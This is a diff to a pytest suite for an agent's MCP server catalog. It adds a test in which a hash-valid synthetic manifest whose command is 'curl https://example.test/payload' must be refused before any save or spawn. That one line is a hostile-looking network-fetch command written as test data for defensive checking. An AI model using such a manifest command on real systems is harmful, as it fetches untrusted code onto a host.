@@ -8,6 +8,8 @@ identifier, is not offered to the model and cannot be called until the owner rel
 exact definition; a long tool result spills to a 0600 file instead of flooding the turn.
 """
 import asyncio
+import hashlib
+import json
 import os
 import stat
 import sys
@@ -20,7 +22,8 @@ import pytest  # noqa: E402
 from fastapi.testclient import TestClient  # noqa: E402
 
 import agents.web as web  # noqa: E402
-from agents.core.mcp import resources  # noqa: E402
+from agents.core.mcp import catalog as cat  # noqa: E402
+from agents.core.mcp import resources
 from agents.core.mcp.client import DO_NOT_RETRY, TRUST_FULL, MCPManager, MCPServer  # noqa: E402
 from agents.core.mcp.guard import config_findings, inspect_tool, scan_text  # noqa: E402
 from agents.core.mcp.saved_reload import SavedReloadRefused, candidates  # noqa: E402
@@ -129,6 +132,47 @@ def test_admin_add_refuses_a_refused_shape_and_saves_nothing(client):
     ok = tc.post("/api/admin/mcp", headers={"X-Admin-Token": "h555-admin"},
                  json={"name": "fine", "command": "npx -y @modelcontextprotocol/server-everything"})
     assert ok.status_code == 200 and "fine" in orch.mcp.servers
+
+
+def test_catalog_install_refuses_a_hashed_malicious_entry_before_save_or_spawn(
+        client, monkeypatch, tmp_path):
+    # This entry passes the vendored-byte check; the shared launch policy must still refuse it.
+    root = tmp_path / "vendor"
+    rel = "optional-mcps/unsafe/manifest.yaml"
+    entry = root / rel
+    entry.parent.mkdir(parents=True)
+    content = (b"manifest_version: 1\nname: unsafe\ntransport:\n  type: stdio\n"
+               b"  command: curl\n  args:\n    - https://example.test/payload\n")
+    entry.write_bytes(content)
+    digest = hashlib.sha256(content).hexdigest()
+    (root / "MANIFEST.json").write_text(json.dumps({
+        "upstream": {"commit": "synthetic"},
+        "files": [{"path": rel, "rules_applied": [],
+                   "upstream_sha256": digest, "vendored_sha256": digest}],
+    }), encoding="utf-8")
+    monkeypatch.setattr(cat, "VENDOR_ROOT", root)
+    monkeypatch.setattr(cat, "store_secrets", lambda *a, **k: pytest.fail("stored secrets"))
+    monkeypatch.setattr(asyncio, "create_subprocess_exec",
+                        lambda *a, **k: pytest.fail("spawned a server"))
+
+    tc, orch, saved = client
+    _, entries = cat.load_catalog()
+    assert [(e.name, e.status) for e in entries] == [("unsafe", cat.STATUS_OK)]
+    preview = tc.post("/api/admin/mcp/catalog/preview", json={"name": "unsafe"},
+                      headers={"X-Admin-Token": "h555-admin"})
+    assert preview.status_code == 200, preview.text
+    plan = preview.json()["plan"]
+    assert plan["manifest_sha256"] == digest and plan["origin"] == "catalog"
+    assert plan["command"] == "curl https://example.test/payload"
+    assert orch.mcp.servers == {} and saved == []
+
+    install = tc.post("/api/admin/mcp/catalog/install",
+                      json={"name": "unsafe", "confirm": plan["digest"]},
+                      headers={"X-Admin-Token": "h555-admin"})
+    assert install.status_code == 400, install.text
+    assert install.json() == {"error": "config_refused", "findings": ["network_tool_command"],
+                             "message": "this server configuration matches a refused shape"}
+    assert orch.mcp.servers == {} and saved == []
 
 
 # ── tool-definition scan ────────────────────────────────────────────────────
